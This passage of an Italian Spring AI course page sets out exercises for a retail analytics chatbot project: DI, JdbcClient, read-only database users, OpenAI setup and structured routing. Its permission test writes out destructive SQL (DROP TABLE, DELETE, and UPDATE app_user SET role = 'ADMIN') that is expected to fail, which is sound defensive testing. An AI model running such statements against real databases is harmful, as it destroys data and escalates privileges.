@@ -1,0 +1,785 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>G · Spring AI — Esercizi e progetto guida</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:ital,wght@0,400;0,600;1,400&family=IBM+Plex+Sans:ital,wght@0,400;0,600;0,700;1,400&display=swap" rel="stylesheet">
+<style>
+:root{--accent:#e6a817;--code-bg:#fffdf0;--prompt-bg:#fffbe6;--warn-bg:#fff8e1;--ok:#2e7d32;--ok-bg:#e8f5e9;
+--label-bg:#f5edd8;--flag:#1565c0;--ic-bg:#f0ede8;--ic:#8b4513;--text:#1d1d1d;--muted:#5b5b5b;--line:#e8e2d4}
+*{box-sizing:border-box}
+html{background:#fff}
+body{background:#fff;color:var(--text);font-family:'IBM Plex Sans',system-ui,sans-serif;font-size:16px;line-height:1.62;margin:0}
+.page{max-width:860px;margin:0 auto;padding:28px 20px 60px}
+a{color:var(--flag)}
+nav.top{display:flex;flex-wrap:wrap;gap:8px 16px;font-size:14px;border-bottom:1px solid var(--line);padding-bottom:10px;margin-bottom:24px}
+nav.top a{text-decoration:none}
+header.cover{border-bottom:3px solid var(--accent);padding-bottom:18px;margin-bottom:26px}
+header.cover .kicker{font-family:'IBM Plex Mono',monospace;font-size:13px;color:var(--muted);letter-spacing:.04em;margin:0}
+header.cover h1{color:var(--accent);font-size:34px;line-height:1.15;margin:6px 0 8px}
+header.cover .sub{font-size:18px;color:#333;margin:0 0 12px}
+.meta{display:flex;flex-wrap:wrap;gap:8px}
+.meta span{background:var(--label-bg);border-radius:4px;padding:2px 9px;font-size:13px}
+h2{color:var(--accent);font-size:25px;line-height:1.25;margin:44px 0 12px;padding-top:6px;border-top:1px solid var(--line)}
+h3{font-size:19px;margin:28px 0 8px}
+h4{font-size:16px;margin:20px 0 6px}
+p,li{overflow-wrap:break-word}
+.toc{background:#fff;border:1px solid var(--line);border-left:3px solid var(--accent);padding:12px 18px;margin:20px 0 28px}
+.toc p{margin:0 0 6px;font-weight:600;color:var(--accent)}
+.toc ol{margin:0;padding-left:22px}
+.toc li{margin:2px 0}
+.toc a{color:var(--text);text-decoration:none}
+.toc a:hover{color:var(--flag)}
+code{font-family:'IBM Plex Mono',monospace;font-size:.88em;background:var(--ic-bg);color:var(--ic);padding:1px 5px;border-radius:3px}
+pre code,.hl code{background:none;color:inherit;padding:0;font-size:inherit}
+.hl{margin:10px 0 18px}
+.hl pre,pre{background:var(--code-bg);border-left:3px solid var(--accent);padding:12px 14px;overflow-x:auto;font-family:'IBM Plex Mono',monospace;font-size:13.5px;line-height:1.5;color:#000;margin:0}
+.code-title{font-family:'IBM Plex Mono',monospace;font-size:12.5px;background:var(--label-bg);display:inline-block;padding:1px 10px;margin:14px 0 0;border-radius:4px 4px 0 0}
+.code-title + .hl{margin-top:0}
+table{border-collapse:collapse;width:100%;margin:12px 0 20px;font-size:14.5px}
+.tbl{overflow-x:auto}
+th,td{border:1px solid var(--line);padding:6px 9px;text-align:left;vertical-align:top}
+thead th{background:var(--accent);color:#fff;font-weight:600}
+tr.excl td{color:#999;text-decoration:line-through}
+.box{border-left:3px solid var(--accent);background:var(--warn-bg);padding:10px 14px;margin:16px 0}
+.box.ok{border-left-color:var(--ok);background:var(--ok-bg)}
+.box.info{border-left-color:var(--flag);background:#eef4fb}
+.box.git{border-left-color:#444;background:#f6f6f4}
+.box-title{font-weight:600;margin:0 0 4px}
+.box > :last-child,.ex > :last-child,.proj > :last-child,.checklist > :last-child{margin-bottom:0}
+.ex{border:1px solid var(--line);border-radius:6px;padding:12px 16px;margin:16px 0}
+.ex-head{font-weight:600;margin:0 0 6px}
+.lvl{display:inline-block;font-size:12px;font-weight:600;padding:1px 8px;border-radius:10px;margin-right:6px;vertical-align:1px}
+.lvl.base{background:var(--ok-bg);color:var(--ok)}
+.lvl.intermedio{background:var(--label-bg);color:#8a6100}
+.lvl.avanzato{background:#fdecea;color:#b3261e}
+details.sol{margin:10px 0 2px;border-top:1px dashed var(--line);padding-top:8px}
+details.sol summary{cursor:pointer;color:var(--flag);font-weight:600;font-size:14.5px}
+details.sol[open] summary{margin-bottom:6px}
+.proj{border:2px solid var(--accent);border-radius:6px;padding:12px 16px;margin:20px 0;background:var(--prompt-bg)}
+.proj-head{font-weight:700;color:#8a6100;margin:0 0 6px}
+.checklist{background:#fff;border:1px dashed var(--accent);padding:10px 16px;margin:18px 0}
+.checklist ul{margin:4px 0;padding-left:20px}
+.flag{color:var(--flag);font-weight:600}
+.mermaid-wrap{border:1px solid var(--line);padding:12px;margin:12px 0 18px;overflow-x:auto;background:#fff}
+.mermaid-wrap pre.mermaid{background:#fff;border:none;font-size:12px;color:#333;margin:0}
+footer{margin-top:50px;border-top:1px solid var(--line);padding-top:12px;font-size:13px;color:var(--muted)}
+/* Pygments: palette standard */
+.hl .k,.hl .kd,.hl .kn,.hl .kp,.hl .kr,.hl .kt,.hl .kc,.hl .nf,.hl .fm,.hl .ow{color:#b8860b;font-weight:700}
+.hl .s,.hl .s1,.hl .s2,.hl .sb,.hl .sc,.hl .se,.hl .sd,.hl .si,.hl .sh,.hl .sx,.hl .sa,.hl .dl{color:#2e7d32}
+.hl .m,.hl .mi,.hl .mf,.hl .mh,.hl .il,.hl .mo,.hl .mb{color:#b85c00}
+.hl .nv,.hl .vi,.hl .vc,.hl .vg{color:#6a1b9a;font-style:italic}
+.hl .c,.hl .c1,.hl .cm,.hl .cs,.hl .ch,.hl .cp,.hl .cpf{color:#6a6a6a;font-style:italic}
+.hl .nd{color:#1565c0}
+.hl .nt{color:#b8860b;font-weight:700}
+.hl .err{border:none;color:#000}
+.hl a,.hl span{text-decoration:none}
+@media (max-width:600px){.page{padding:18px 16px 40px}header.cover h1{font-size:27px}h2{font-size:21px}}
+@media print{
+ @page{size:A4;margin:12mm 0}
+ body{font-size:11pt}
+ .page{max-width:none;padding:0 12mm}
+ nav.top{display:none}
+ a{color:inherit;text-decoration:none}
+ pre,.hl pre{white-space:pre-wrap;word-break:break-word;font-size:9pt}
+ .hl,.ex,.box,.proj,table,.checklist,details.sol,.code-title{break-inside:avoid}
+ h2,h3{break-after:avoid}
+ h2{break-before:auto}
+}
+h3.part{font-size:20px;color:#8a6100;border-bottom:2px solid var(--accent);padding-bottom:4px;margin:38px 0 14px}
+details.sol>summary{cursor:pointer}
+.sintesi-lista li{margin:3px 0}
+.parere{border:2px solid var(--accent);background:#fffdf0;padding:12px 16px;margin:24px 0}
+</style>
+</head>
+<body>
+<div class="page">
+<nav class="top"><a href="index.html">Guide</a> <a href="../index.html">&larr; Presentazione del progetto</a> <a href="07_G_Spring_AI_Teoria.html">Teoria</a> <a href="07_G_Spring_AI_Esercizi.html">Esercizi</a> <a href="S_G_Soluzione_Guida_G.html">Soluzione</a></nav>
+<header class="cover">
+<p class="kicker">Percorso Java + AI · Guida G · Esercizi</p>
+<h1>Spring AI: esercizi e progetto guida</h1>
+<p class="sub">27 esercizi in nove moduli e il progetto retail-insight-api costruito tappa dopo tappa, con commit e checklist</p>
+<div class="meta"><span>Spring Boot 4.1.3</span><span>Spring AI 2.0.3</span><span>27 esercizi</span><span>9 tappe</span></div>
+</header>
+<div class="toc"><p>Indice</p><ol><li><a href="#sintesi">Sintesi</a></li><li><a href="#g1">G1 · Spring Boot, dati e API</a></li><li><a href="#g2">G2 · ChatClient, output strutturato e OpenAI</a></li><li><a href="#g3">G3 · Strumenti con @Tool</a></li><li><a href="#g4">G4 · Memoria</a></li><li><a href="#g5">G5 · RAG con pgvector</a></li><li><a href="#g6">G6 · Il chatbot con confini</a></li><li><a href="#g7">G7 · Accesso e sicurezza</a></li><li><a href="#g8">G8 · Interfaccia React con Tabler</a></li><li><a href="#g9">G9 · Test, contenitori, GitHub</a></li><li><a href="#riepilogo">Riepilogo</a></li><li><a href="#fonti">Fonti</a></li><li><a href="#parere">Parere finale</a></li></ol></div>
+<h2 id="sintesi">Sintesi</h2>
+<div class="box info"><p class="box-title">Come si usa questa guida</p><p>Tre blocchi per ogni modulo G1–G9: <strong>esercizi</strong> a tre livelli (base, intermedio, avanzato) con soluzione a scomparsa, il <strong>progetto guida</strong> (la tappa del progetto <code>retail-insight-api</code> da costruire in quel modulo, con commit e checklist) e l'<strong>autoverifica</strong>. La teoria sta nella guida «Teoria»; il progetto finito e commentato nella guida «Soluzione».</p><p><strong>Ritmo suggerito (SMART):</strong> un modulo per sessione di 2–3 ore; criterio di successo di ogni tappa: <code>mvn verify</code> verde e il comando indicato nella checklist con l'output atteso. Durata totale prevista: 9 sessioni.</p></div>
+<div class="box warn"><p class="box-title">Prima di iniziare</p><p>Servono Java 21, Maven 3.9, Node 22, Docker (o un PostgreSQL 16 con pgvector) e una chiave OpenAI <strong>tua</strong>, da tenere solo in <code>.env</code>. Se non hai la chiave, le tappe G1, G7, G8 e G9 si svolgono comunque; per le altre il progetto soluzione include un server OpenAI simulato (<code>tools/mock-openai</code>) con cui provare l'intero percorso, sapendo che non valuta la qualità delle risposte.</p></div>
+<h3 class="part">Parte 2 · Esercizi e progetto guida</h3>
+<h2 id="g1">G1 · Spring Boot, dati e API</h2>
+<div class="ex" id="es1">
+<p class="ex-head"><span class="lvl base">Base</span> Esercizio 1 · Un endpoint di prova con iniezione dal costruttore</p>
+<p><strong>A cosa serve.</strong> Vedere l'iniezione delle dipendenze al lavoro, prima di usare qualsiasi libreria AI.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Crea un <code>@RestController</code> <code>PingController</code> che riceve nel costruttore un <code>Clock</code> (bean che dichiari in una <code>@Configuration</code>) e risponde a <code>GET /api/ping</code> con <code>{"ora": "..."}</code>. Poi scrivi un test unitario che passa un <code>Clock.fixed(...)</code> senza avviare Spring.</p>
+<p class="code-title">PingController (traccia)</p>
+<div class="hl"><pre><span></span><span class="nd">@RestController</span>
+<span class="kd">class</span> <span class="nc">PingController</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kd">private</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">Clock</span><span class="w"> </span><span class="n">clock</span><span class="p">;</span>
+<span class="w">    </span><span class="n">PingController</span><span class="p">(</span><span class="n">Clock</span><span class="w"> </span><span class="n">clock</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="k">this</span><span class="p">.</span><span class="na">clock</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">clock</span><span class="p">;</span><span class="w"> </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@GetMapping</span><span class="p">(</span><span class="s">"/api/ping"</span><span class="p">)</span>
+<span class="w">    </span><span class="n">Map</span><span class="o">&lt;</span><span class="n">String</span><span class="p">,</span><span class="w"> </span><span class="n">String</span><span class="o">&gt;</span><span class="w"> </span><span class="nf">ping</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="n">Map</span><span class="p">.</span><span class="na">of</span><span class="p">(</span><span class="s">"ora"</span><span class="p">,</span><span class="w"> </span><span class="n">clock</span><span class="p">.</span><span class="na">instant</span><span class="p">().</span><span class="na">toString</span><span class="p">());</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Il test restituisce sempre la stessa ora.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Se il costruttore è l'unico, non serve <code>@Autowired</code>. Nel test si crea l'oggetto a mano: nessun contesto Spring, quindi tempo di esecuzione di millisecondi.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Il test: <code>new PingController(Clock.fixed(Instant.parse("2026-11-30T10:00:00Z"), ZoneOffset.UTC)).ping()</code> restituisce <code>{ora=2026-11-30T10:00:00Z}</code>. Un <code>Clock</code> iniettato rende deterministico ogni codice che dipende dall'ora: lo stesso principio è usato dalla quota giornaliera del chatbot.</p></details>
+</div>
+<div class="ex" id="es2">
+<p class="ex-head"><span class="lvl intermedio">Intermedio</span> Esercizio 2 · Una query con parametri nominati e il periodo non valido</p>
+<p><strong>A cosa serve.</strong> Imparare <code>JdbcClient</code> e il formato standard degli errori.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Aggiungi <code>GET /api/sales/by-store?from=&amp;to=</code> che restituisce il fatturato per negozio con <code>JdbcClient</code> e parametri nominati. Se <code>to</code> precede <code>from</code> rispondi 400 con un Problem Details il cui <code>detail</code> dice quali date sono sbagliate. Prova con <code>curl</code> e confronta l'errore con quello atteso.</p>
+<p><strong>Output atteso.</strong></p>
+<p class="code-title">Errore atteso (output reale del progetto)</p>
+<div class="hl"><pre><span></span>HTTP 400
+{
+  "detail": "la data finale 2026-11-01 precede quella iniziale 2026-11-30",
+  "instance": "/api/reports/by-store",
+  "status": 400,
+  "title": "Bad Request"
+}
+</pre></div>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Il messaggio nomina i valori ricevuti: l'utente capisce che cosa correggere. Nessuna traccia dello stack nella risposta.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Un <code>@RestControllerAdvice</code> trasforma l'eccezione di dominio in <code>ProblemDetail</code>. Il dettaglio tecnico va solo nel log. Controlla anche che nella query le date siano parametri (<code>:from</code>, <code>:to</code>) e non concatenate.</p></details>
+</div>
+<div class="ex" id="es3">
+<p class="ex-head"><span class="lvl avanzato">Avanzato</span> Esercizio 3 · Due DataSource, due permessi</p>
+<p><strong>A cosa serve.</strong> Capire perché Spring Boot «si fa da parte» e come si prova che una connessione non può scrivere.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Dichiara due <code>DataSource</code> (proprietario <code>@Primary</code>, sola lettura) e due <code>JdbcClient</code>, uno con <code>@Qualifier("readOnly")</code>. Scrivi un test d'integrazione che con la connessione a sola lettura prova un <code>INSERT</code> e si aspetta «permission denied» nella root cause.</p>
+<p class="code-title">DataSourceConfig.java · soluzione (parte)</p>
+<div class="hl"><pre><span></span><span class="nd">@Bean</span>
+<span class="nd">@Primary</span>
+<span class="kd">public</span><span class="w"> </span><span class="n">JdbcClient</span><span class="w"> </span><span class="nf">ownerJdbc</span><span class="p">(</span><span class="n">DataSource</span><span class="w"> </span><span class="n">dataSource</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">JdbcClient</span><span class="p">.</span><span class="na">create</span><span class="p">(</span><span class="n">dataSource</span><span class="p">);</span>
+<span class="p">}</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Il test passa con <code>rootCause()</code> che contiene «permission denied».</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Il messaggio principale di Spring è generico (<code>BadSqlGrammarException</code>): il testo di PostgreSQL sta nella causa originale.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p class="code-title">ReadOnlyDbIT.java · soluzione</p>
+<div class="hl"><pre><span></span><span class="cm">/**</span>
+<span class="cm"> * L'ultima difesa del chatbot sono i permessi del database, non il codice: l'utente agent_ro legge la vista delle vendite</span>
+<span class="cm"> * e i frammenti dei documenti, e nient'altro. Se qualcuno allargasse i GRANT per sbaglio, questi test falliscono.</span>
+<span class="cm"> */</span>
+<span class="nd">@EnabledIfEnvironmentVariable</span><span class="p">(</span><span class="n">named</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"TEST_DB_URL"</span><span class="p">,</span><span class="w"> </span><span class="n">matches</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">".+"</span><span class="p">)</span>
+<span class="kd">class</span> <span class="nc">ReadOnlyDbIT</span><span class="w"> </span><span class="kd">extends</span><span class="w"> </span><span class="n">AbstractIT</span><span class="w"> </span><span class="p">{</span>
+
+<span class="w">    </span><span class="nd">@Autowired</span>
+<span class="w">    </span><span class="nd">@Qualifier</span><span class="p">(</span><span class="s">"readOnly"</span><span class="p">)</span>
+<span class="w">    </span><span class="n">JdbcClient</span><span class="w"> </span><span class="n">readOnly</span><span class="p">;</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">canReadTheSalesViewAndTheDocumentChunks</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">assertThat</span><span class="p">(</span><span class="n">readOnly</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"SELECT count(*) FROM v_sales_enriched"</span><span class="p">).</span><span class="na">query</span><span class="p">(</span><span class="n">Long</span><span class="p">.</span><span class="na">class</span><span class="p">).</span><span class="na">single</span><span class="p">()).</span><span class="na">isNotNegative</span><span class="p">();</span>
+<span class="w">        </span><span class="n">assertThat</span><span class="p">(</span><span class="n">readOnly</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"SELECT count(*) FROM doc_chunks"</span><span class="p">).</span><span class="na">query</span><span class="p">(</span><span class="n">Long</span><span class="p">.</span><span class="na">class</span><span class="p">).</span><span class="na">single</span><span class="p">()).</span><span class="na">isNotNegative</span><span class="p">();</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">cannotReadUsersQuotasOrConversations</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="n">String</span><span class="w"> </span><span class="n">table</span><span class="w"> </span><span class="p">:</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">String</span><span class="o">[]</span><span class="p">{</span><span class="s">"app_user"</span><span class="p">,</span><span class="w"> </span><span class="s">"usage_counter"</span><span class="p">,</span><span class="w"> </span><span class="s">"chat_conversation"</span><span class="p">,</span><span class="w"> </span><span class="s">"agent_memory"</span><span class="p">,</span><span class="w"> </span><span class="s">"spring_ai_chat_memory"</span><span class="p">,</span><span class="w"> </span><span class="s">"sales"</span><span class="p">,</span><span class="w"> </span><span class="s">"products"</span><span class="p">,</span><span class="w"> </span><span class="s">"stores"</span><span class="p">,</span><span class="w"> </span><span class="s">"categories"</span><span class="p">,</span><span class="w"> </span><span class="s">"flyway_schema_history"</span><span class="p">})</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="n">assertThatThrownBy</span><span class="p">(()</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="n">readOnly</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"SELECT * FROM "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">table</span><span class="p">).</span><span class="na">query</span><span class="p">().</span><span class="na">listOfRows</span><span class="p">())</span>
+<span class="w">                    </span><span class="p">.</span><span class="na">as</span><span class="p">(</span><span class="s">"agent_ro non deve leggere "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">table</span><span class="p">).</span><span class="na">rootCause</span><span class="p">().</span><span class="na">hasMessageContaining</span><span class="p">(</span><span class="s">"permission denied"</span><span class="p">);</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nd">@Test</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="nf">cannotWriteAnything</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">assertThatThrownBy</span><span class="p">(()</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="n">readOnly</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"INSERT INTO sales (sale_date, store_id, sku, quantity, unit_price) VALUES (now(), 'S1', 'GI-06', 1, 1)"</span><span class="p">).</span><span class="na">update</span><span class="p">())</span>
+<span class="w">                </span><span class="p">.</span><span class="na">isInstanceOf</span><span class="p">(</span><span class="n">Exception</span><span class="p">.</span><span class="na">class</span><span class="p">);</span>
+<span class="w">        </span><span class="n">assertThatThrownBy</span><span class="p">(()</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="n">readOnly</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"DELETE FROM doc_chunks"</span><span class="p">).</span><span class="na">update</span><span class="p">()).</span><span class="na">isInstanceOf</span><span class="p">(</span><span class="n">Exception</span><span class="p">.</span><span class="na">class</span><span class="p">);</span>
+<span class="w">        </span><span class="n">assertThatThrownBy</span><span class="p">(()</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="n">readOnly</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"UPDATE app_user SET role = 'ADMIN'"</span><span class="p">).</span><span class="na">update</span><span class="p">()).</span><span class="na">isInstanceOf</span><span class="p">(</span><span class="n">Exception</span><span class="p">.</span><span class="na">class</span><span class="p">);</span>
+<span class="w">        </span><span class="n">assertThatThrownBy</span><span class="p">(()</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="n">readOnly</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"DROP TABLE doc_chunks"</span><span class="p">).</span><span class="na">update</span><span class="p">()).</span><span class="na">isInstanceOf</span><span class="p">(</span><span class="n">Exception</span><span class="p">.</span><span class="na">class</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span>
+</pre></div>
+</details>
+</div>
+<div class="proj">
+<p class="proj-head">Progetto guida · tappa G1 · scheletro, dati, sicurezza dei segreti</p>
+<ol><li>Crea il progetto Spring Boot 4.1.3 (Java 21, Maven) con gli starter della tabella della teoria; pacchetto <code>io.github.auticad.retailapi</code>.</li><li>Scrivi le migrazioni <code>V1</code>–<code>V3</code> (schema, dati di riferimento, tabelle applicative); importa <code>data/sales.csv</code>.</li><li>Crea <code>.gitignore</code> <strong>prima</strong> del primo commit (<code>.env</code>, <code>target/</code>, <code>node_modules/</code>, <code>frontend/dist/</code>) e <code>.env.example</code> senza segreti.</li><li>Configura <code>application.yaml</code> con <code>${VARIABILE}</code> e <strong>nessun valore predefinito</strong> per le password.</li><li>Esponi 5 endpoint di lettura (catalogo, fatturato per negozio, classifica, margine per categoria, confronto) con validazione e Problem Details.</li><li>Commit: <code>git commit -m "G1: scheletro, dati e API di lettura"</code>.</li></ol>
+<div class="checklist">
+<p class="box-title">Autoverifica</p>
+<ul><li><code>mvn verify</code> verde</li><li><code>git ls-files | grep -E "(^|/)\.env$"</code> non stampa nulla</li><li>avvio senza <code>DB_PASSWORD</code> → errore chiaro e immediato</li><li><code>curl</code> con date invertite → 400 con <code>detail</code> leggibile</li><li>fatturato per negozio: Monza Centro 78.659,48 € in testa (dati di esempio della soluzione)</li></ul>
+</div>
+</div>
+<h2 id="g2">G2 · ChatClient, output strutturato e OpenAI</h2>
+<div class="ex" id="es4">
+<p class="ex-head"><span class="lvl base">Base</span> Esercizio 4 · Configurare OpenAI senza scrivere la chiave nel codice</p>
+<p><strong>A cosa serve.</strong> Configurare il fornitore con le variabili d'ambiente e riconoscere l'errore più frequente.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Crea <code>.env</code> (formato <code>CHIAVE=valore</code>, senza apici) con <code>OPENAI_API_KEY</code>, <code>OPENAI_BASE_URL=https://api.openai.com/v1</code>, <code>OPENAI_CHAT_MODEL</code>. Avvia l'app e chiama una funzione AI (voce 16). Poi togli <code>/v1</code> dal base-url e osserva l'errore.</p>
+<p><strong>Output atteso.</strong></p>
+<p>Con <code>/v1</code> corretto la risposta arriva; senza, l'errore è 404 dal provider e l'app risponde <strong>503</strong> con un messaggio generico (nessun dettaglio della richiesta).</p><p><strong>Il codice, in breve.</strong></p>
+<p>Spring AI 2.0.3 con l'SDK OpenAI non aggiunge <code>/v1</code>: il percorso è <code>base-url + /chat/completions</code>.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Verifica anche che <code>git status</code> non mostri <code>.env</code>. Con la chiave assente l'applicazione parte comunque e le funzioni AI rispondono 503: il resto del menu continua a funzionare.</p></details>
+</div>
+<div class="ex" id="es5">
+<p class="ex-head"><span class="lvl intermedio">Intermedio</span> Esercizio 5 · Output strutturato con un enum</p>
+<p><strong>A cosa serve.</strong> Ottenere un oggetto Java affidabile dal modello.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Scrivi <code>record RouteDecision(Route route)</code> e un metodo che chiede al modello di classificare una domanda con <code>.entity(RouteDecision.class)</code>. Poi scrivi un test unitario con un <code>ModelGateway</code> finto che restituisce <code>OUT_OF_SCOPE</code> e verifica che il chiamante non apra nessuno strumento.</p>
+<p class="code-title">QuestionRouter.java · soluzione</p>
+<div class="hl"><pre><span></span><span class="kd">public</span><span class="w"> </span><span class="n">Route</span><span class="w"> </span><span class="nf">route</span><span class="p">(</span><span class="n">String</span><span class="w"> </span><span class="n">question</span><span class="p">,</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">previousQuestion</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">StringBuilder</span><span class="w"> </span><span class="n">user</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">StringBuilder</span><span class="p">();</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">previousQuestion</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="kc">null</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="o">!</span><span class="n">previousQuestion</span><span class="p">.</span><span class="na">isBlank</span><span class="p">())</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">user</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">"&lt;domanda_precedente&gt;"</span><span class="p">).</span><span class="na">append</span><span class="p">(</span><span class="n">neutralize</span><span class="p">(</span><span class="n">previousQuestion</span><span class="p">)).</span><span class="na">append</span><span class="p">(</span><span class="s">"&lt;/domanda_precedente&gt;\n"</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="n">user</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">"&lt;domanda&gt;"</span><span class="p">).</span><span class="na">append</span><span class="p">(</span><span class="n">neutralize</span><span class="p">(</span><span class="n">question</span><span class="p">)).</span><span class="na">append</span><span class="p">(</span><span class="s">"&lt;/domanda&gt;"</span><span class="p">);</span>
+<span class="w">    </span><span class="n">List</span><span class="o">&lt;</span><span class="n">Message</span><span class="o">&gt;</span><span class="w"> </span><span class="n">messages</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">List</span><span class="p">.</span><span class="na">of</span><span class="p">(</span><span class="k">new</span><span class="w"> </span><span class="n">SystemMessage</span><span class="p">(</span><span class="n">system</span><span class="p">),</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">UserMessage</span><span class="p">(</span><span class="n">user</span><span class="p">.</span><span class="na">toString</span><span class="p">()));</span>
+<span class="w">    </span><span class="n">RouteDecision</span><span class="w"> </span><span class="n">decision</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">gateway</span><span class="p">.</span><span class="na">structured</span><span class="p">(</span><span class="n">messages</span><span class="p">,</span><span class="w"> </span><span class="n">RouteDecision</span><span class="p">.</span><span class="na">class</span><span class="p">);</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">decision</span><span class="p">.</span><span class="na">route</span><span class="p">()</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="kc">null</span><span class="w"> </span><span class="o">?</span><span class="w"> </span><span class="n">Route</span><span class="p">.</span><span class="na">OUT_OF_SCOPE</span><span class="w"> </span><span class="p">:</span><span class="w"> </span><span class="n">decision</span><span class="p">.</span><span class="na">route</span><span class="p">();</span>
+<span class="p">}</span>
+</pre></div>
+<p><strong>Output atteso.</strong></p>
+<p>Il test passa senza rete e senza chiave.</p>
+<p><strong>Il codice, in breve.</strong></p>
+<p>Il tipo <code>enum</code> limita le risposte possibili: lo schema JSON dice al modello i valori ammessi.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
+<p>Il test del router (<code>QuestionRouterTest</code>) usa un gateway finto: così verifichi la <em>logica</em> (rotta → comportamento) senza pagare il modello. La <em>qualità</em> della classificazione si valuta a parte, con domande vere.</p></details>
+</div>
+<div class="ex" id="es6">
+<p class="ex-head"><span class="lvl avanzato">Avanzato</span> Esercizio 6 · Il costo di un'ora di prove</p>
+<p><strong>A cosa serve.</strong> Imparare a fare un budget prima di scoprirlo in fattura.</p>
+<p><strong>Che cosa fare.</strong></p>
+<p>Con i prezzi che trovi <strong>oggi</strong> nella pagina OpenAI, calcola il costo di 100 domande da 3.000 token in ingresso e 500 in uscita, e di un ciclo difettoso che ripete la chiamata 1.000 volte. Spiega quale parte del progetto limita il secondo scenario.</p>
+<p><strong>Output atteso.</strong></p>
+<p>Con 0,10 $ e 0,50 $ per milione (prezzi dell'11–12 dicembre 2026, da riverificare): 100 domande ≈ 0,055 $; 1.000 chiamate difettose ≈ 0,55 $. Cifre piccole: il rischio non è il modello economico ma un modello più costoso o un testo molto più lungo.</p><p><strong>Il codice, in breve.</strong></p>
+<p>Il calcolo: <code>token_in × prezzo_in / 10⁶ + token_out × prezzo_out / 10⁶</code>, moltiplicato per le chiamate.</p>
+<details class="sol"><summary>Soluzione e commento</summary>
